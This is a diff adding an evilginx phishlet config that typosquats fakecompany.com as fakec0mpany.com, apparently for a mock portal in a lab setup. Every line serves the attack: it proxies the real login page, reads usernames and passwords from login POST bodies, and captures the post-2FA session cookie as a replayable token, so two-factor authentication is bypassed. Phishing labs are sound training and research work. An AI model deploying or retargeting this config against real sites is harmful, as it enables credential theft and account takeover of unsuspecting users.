@@ -1,0 +1,41 @@
+# evilginx phishlet — typosquats fakecompany.com as fakec0mpany.com
+#
+# `proxy_hosts` define the ORIGINAL site(s) evilginx will mirror. The
+# phishing (typosquat) domain is set globally with `config domain` (see
+# setup.sh / README), so evilginx serves these hosts under fakec0mpany.com.
+#
+# `auto_filter: true` makes evilginx rewrite the original domain in HTML/JS
+# responses to the phishing domain automatically, so a simple site like our
+# mock portal needs no manual `sub_filters`.
+min_ver: '3.0.0'
+
+proxy_hosts:
+  - {phish_sub: '', orig_sub: '', domain: 'fakecompany.com', session: true, is_landing: true, auto_filter: true}
+  - {phish_sub: 'www', orig_sub: 'www', domain: 'fakecompany.com', session: true, is_landing: false, auto_filter: true}
+
+# Cookies evilginx will capture and expose as replayable "auth tokens".
+# `session` is the Flask session cookie. `auth_urls` tells evilginx to only
+# finalize the session once the victim reaches /dashboard (i.e. AFTER the
+# 2FA step), so the captured cookie is the post-2FA one, not the pre-auth
+# placeholder.
+auth_urls:
+  - '/dashboard'
+auth_tokens:
+  - domain: '.fakecompany.com'
+    keys: ['session']
+
+# Form fields evilginx reads out of the login POST body.
+credentials:
+  username:
+    key: 'username'
+    search: '(.*)'
+    type: 'post'
+  password:
+    key: 'password'
+    search: '(.*)'
+    type: 'post'
+
+# The real site's login page (must match a host in proxy_hosts).
+login:
+  domain: 'fakecompany.com'
+  path: '/login'
